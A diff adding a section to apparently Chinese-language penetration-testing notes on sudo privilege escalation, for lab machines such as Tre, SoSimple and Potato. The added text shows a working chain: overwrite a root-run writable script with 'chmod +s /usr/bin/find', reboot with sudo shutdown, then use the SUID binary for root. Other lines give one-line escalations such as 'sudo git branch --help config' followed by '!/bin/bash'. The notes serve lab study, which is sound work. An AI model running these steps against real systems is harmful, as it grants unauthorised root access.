@@ -117,10 +117,32 @@ GTFOBins 是一個精心策劃的 Unix 二進制檔案列表，這些檔案可�
 
 ---
 
+## 💥 可寫系統腳本配合 Sudo Shutdown 提權
+當 `sudo -l` 顯示當前使用者可免密碼以 `root` 權限執行 `/sbin/shutdown`（或 `/sbin/reboot`），單獨執行該指令並無法直接取得 Shell；但若透過 `linpeas.sh` 或 `pspy64` 發現某個於開機啟動或由 `root` 定期執行的系統腳本（例如 `/usr/bin/check-system`）對一般使用者具備寫入權限（`-rw----rw-`），即可藉此串聯提權：
+1.  **確認 root 執行腳本與寫入權限**：
+    ```bash
+    ./pspy64
+    ls -l /usr/bin/check-system
+    ```
+2.  **寫入 SUID 賦權指令至可寫腳本**：
+    ```bash
+    echo 'chmod +s /usr/bin/find' > /usr/bin/check-system
+    # 或寫入 chmod +s /usr/bin/nano
+    ```
+3.  **利用 Sudo 權限重啟系統觸發執行**：
+    ```bash
+    sudo /sbin/shutdown -r now
+    ```
+4.  **重啟後利用 SUID 二進位檔提權**：
+    重新登入後即可使用被賦予 SUID 的 `/usr/bin/find`（或 `nano`）搭配 GTFOBins 取得 `root` 權限。
+
+---
+
 # 實戰關聯
 *   **靶機應用實例**：
     *   [[SoSimple]]（利用 `sudo -u steven service ../../bin/bash` 切換使用者；隨後利用不存在的 `/opt/tools/server-health.sh` 腳本取得 `root` 權限）。
     *   [[Potato]]（利用 Sudo 權限 `(ALL : ALL) /bin/nice /notes/*` 中的萬用字元與路徑走訪漏洞，執行 `sudo /bin/nice /notes/../bin/bash` 或呼叫家目錄的可執行腳本提權至 `root`）。
     *   [[Beyond]]（利用 `sudo git branch --help config` 進入分頁器，輸入 `!/bin/bash` 成功提權至 `root`）。
     *   [[OSCP-A]]（切換帳號至 `chloe` 後執行 `sudo -l` 發現具備 `(ALL : ALL) ALL` 權限，直接使用 `sudo su` 切換至 `root` 權限）。
+    *   [[Tre]]（`tre` 具備 `NOPASSWD: /sbin/shutdown` 權限，透過 `pspy64` / `linpeas.sh` 發現全域可寫腳本 `/usr/bin/check-system` 由 `root` 執行；寫入 `chmod +s /usr/bin/find` 並執行 `sudo /sbin/shutdown -r now` 重啟後提權至 `root`）。
 
